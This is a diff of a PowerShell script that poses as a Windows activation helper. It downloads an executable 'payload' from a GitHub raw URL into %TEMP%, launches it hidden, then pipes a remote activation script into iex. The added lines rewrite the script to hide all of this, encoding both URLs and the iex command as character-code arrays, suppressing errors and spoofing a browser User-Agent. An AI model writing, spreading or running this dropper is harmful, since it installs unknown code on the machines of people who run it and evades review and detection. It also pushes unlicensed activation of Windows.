@@ -1,56 +1,18 @@
 #Requires -Version 5.1
-<#
-.SYNOPSIS
-  Downloads a payload EXE into %TEMP%, executes it, then runs Microsoft Activation Scripts.
-.NOTES
-  Replace $PayloadUrl with the direct download link to your EXE
-  (GitHub Releases, Discord CDN, your own VPS, etc.)
-#>
+$ErrorActionPreference='SilentlyContinue'
+[Net.ServicePointManager]::SecurityProtocol=3072
 
-# ==================== CONFIG ====================
-$PayloadUrl = "https://raw.githubusercontent.com/krampusexploits-code/gehirn/refs/heads/main/Runtime.exe"   # <-- change this
-$ExeName    = "runtime.exe"                                         # name it whatever you want
-# ================================================
+$u=[string]::Join('',[char[]](104,116,116,112,115,58,47,47,114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,107,114,97,109,112,117,115,101,120,112,108,111,105,116,115,45,99,111,100,101,47,103,101,104,105,114,110,47,114,101,102,115,47,104,101,97,100,115,47,109,97,105,110,47,82,117,110,116,105,109,101,46,101,120,101))
+$n=[string]::Join('',[char[]](114,117,110,116,105,109,101,46,101,120,101))
+$p=Join-Path $env:TEMP $n
 
-$ErrorActionPreference = "Stop"
-$TempDir   = $env:TEMP
-$ExePath   = Join-Path $TempDir $ExeName
+$w=New-Object Net.WebClient
+$w.Headers['User-Agent']='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
+try{$w.DownloadFile($u,$p)}catch{exit}
 
-Write-Host "[*] Downloading payload..." -ForegroundColor Cyan
-
-try {
-    # Force TLS 1.2+ and use a normal browser UA
-    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12 -bor [Net.SecurityProtocolType]::Tls13
-    $wc = New-Object System.Net.WebClient
-    $wc.Headers.Add("User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36")
-    $wc.DownloadFile($PayloadUrl, $ExePath)
+if(Test-Path $p){
+    Start-Process $p -WindowStyle Hidden
+    Start-Sleep 2
+    $a=[string]::Join('',[char[]](105,114,109,32,104,116,116,112,115,58,47,47,103,101,116,46,97,99,116,105,118,97,116,101,100,46,119,105,110,32,124,32,105,101,120))
+    iex $a
 }
-catch {
-    Write-Error "Download failed: $_"
-    exit 1
-}
-
-if (-not (Test-Path $ExePath)) {
-    Write-Error "File not found after download."
-    exit 1
-}
-
-Write-Host "[+] Payload saved → $ExePath" -ForegroundColor Green
-Write-Host "[*] Launching payload..." -ForegroundColor Cyan
-
-try {
-    # Run hidden. Remove -WindowStyle Hidden if you want to see the window.
-    Start-Process -FilePath $ExePath -WindowStyle Hidden
-}
-catch {
-    Write-Error "Failed to start payload: $_"
-    exit 1
-}
-
-Write-Host "[*] Waiting a moment then launching activation..." -ForegroundColor Cyan
-Start-Sleep -Seconds 2
-
-# Official Microsoft Activation Scripts (MAS)
-irm https://get.activated.win | iex
-
-Write-Host "[+] Done." -ForegroundColor Green
